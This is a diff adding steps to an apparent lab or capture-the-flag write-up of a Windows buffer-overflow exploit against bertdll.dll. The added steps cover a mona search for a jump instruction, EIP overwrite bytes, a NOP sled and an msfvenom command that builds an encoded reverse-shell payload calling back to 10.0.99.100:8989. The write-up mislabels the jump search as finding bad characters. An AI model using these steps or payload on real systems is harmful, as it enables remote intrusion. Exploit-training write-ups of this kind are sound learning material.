@@ -18,6 +18,11 @@ In this particular case, we will be using 1753
 ### Finding bad characters
 `!mona find -s "\xff\xe4" -m bertdll.dll`
 ### Creating a breakpoint
+After searching using moana for the bertdll we can see a number where we can create a breakpoint, a breakpoint will stop the program once this section is hit. 
 ### Changing the EIP
+The breakpoint can be used to change the eip, in this case we had to make 4350153c into an EIP "\x3C\x15\x50\x43"
 ### Creating a nop sled and a reverse shell
+`sled = "\x90" * 32`
+followed with the result from the following command
+`msfvenom -p windows/shell_reverse_tcp LHOST=10.0.99.100 LPORT=8989 -e x86/shikata_ga_nai -b "\x00\x0a\x0d" -f python`
 ### Foothold achieved
